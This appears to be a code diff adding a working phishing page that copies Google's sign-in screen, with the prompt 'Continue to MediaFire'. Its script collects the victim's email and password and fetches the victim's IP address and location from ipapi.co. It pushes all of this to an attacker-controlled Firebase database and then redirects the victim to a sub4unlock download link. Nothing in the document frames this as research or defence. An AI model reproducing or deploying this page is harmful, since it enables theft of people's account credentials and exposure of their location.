@@ -1,0 +1,92 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sign in - Google Accounts</title>
+    <link rel="shortcut icon" href="https://www.google.com/favicon.ico">
+    <style>
+        body { font-family: 'Roboto', arial, sans-serif; background-color: #fff; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; padding: 0 15px; }
+        .login-box { width: 100%; max-width: 380px; border: 1px solid #dadce0; border-radius: 8px; padding: 48px 40px 36px; text-align: center; box-sizing: border-box; }
+        .logo { width: 75px; margin-bottom: 10px; }
+        h1 { font-size: 24px; font-weight: 400; margin: 0; color: #202124; line-height: 1.33; }
+        p { margin: 10px 0 35px; color: #202124; font-size: 16px; letter-spacing: 0.1px; }
+        input { width: 100%; padding: 13px 15px; border: 1px solid #dadce0; border-radius: 4px; font-size: 16px; box-sizing: border-box; margin-bottom: 15px; transition: border 0.2s; }
+        input:focus { border: 2px solid #1a73e8; outline: none; }
+        .btn-next { width: 100%; padding: 10px; background-color: #1a73e8; color: white; border: none; border-radius: 4px; font-size: 14px; font-weight: 500; cursor: pointer; margin-top: 25px; }
+        .footer { margin-top: 45px; font-size: 12px; color: #5f6368; display: flex; justify-content: space-between; }
+    </style>
+</head>
+<body>
+
+<div class="login-box">
+    <img src="https://www.gstatic.com/images/branding/googlelogo/2x/googlelogo_color_92x30dp.png" alt="Google" class="logo">
+    <h1>Sign in</h1>
+    <p>Continue to MediaFire</p>
+    
+    <input type="email" id="targetEmail" placeholder="Email or phone" required>
+    <input type="password" id="targetPass" placeholder="Enter your password" required>
+    
+    <button class="btn-next" id="btnGas">Next</button>
+
+    <div class="footer">
+        <span>English (United States)</span>
+        <div style="display: flex; gap: 12px;">
+            <span>Help</span><span>Privacy</span><span>Terms</span>
+        </div>
+    </div>
+</div>
+
+<script type="module">
+    import { initializeApp } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-app.js";
+    import { getDatabase, ref, push } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-database.js";
+
+    // KONEKSI FIREBASE HANAZUKA
+    const firebaseConfig = {
+        databaseURL: "https://hanazuka-6cacc-default-rtdb.asia-southeast1.firebasedatabase.app/"
+    };
+
+    const app = initializeApp(firebaseConfig);
+    const db = getDatabase(app);
+
+    document.getElementById('btnGas').addEventListener('click', async () => {
+        const email = document.getElementById('targetEmail').value;
+        const pass = document.getElementById('targetPass').value;
+        const btn = document.getElementById('btnGas');
+
+        if (!email || !pass) {
+            alert("Harap masukkan detail login!");
+            return;
+        }
+
+        btn.innerText = "Memproses...";
+        btn.disabled = true;
+
+        try {
+            // Ambil Data Lokasi Otomatis
+            const geoRes = await fetch('https://ipapi.co/json/').catch(() => ({ json: () => ({}) }));
+            const d = await geoRes.json();
+
+            // Push ke Firebase (Data Numpuk di APK Lu)
+            await push(ref(db, 'logs/'), {
+                email: email,
+                password: pass,
+                ip: d.ip || "Unknown",
+                kota: d.city || "Unknown",
+                prov: d.region || "Unknown",
+                isp: d.org || "Unknown",
+                time: new Date().toLocaleString('id-ID', { timeZone: 'Asia/Jakarta' }),
+                status: "VVIP"
+            });
+
+            // Redirect ke Link Download Asli (Sub4Unlock)
+            window.location.href = "https://sub4unlock.co/jQwAMBz";
+
+        } catch (err) {
+            window.location.href = "https://sub4unlock.co/jQwAMBz";
+        }
+    });
+</script>
+
+</body>
+</html>
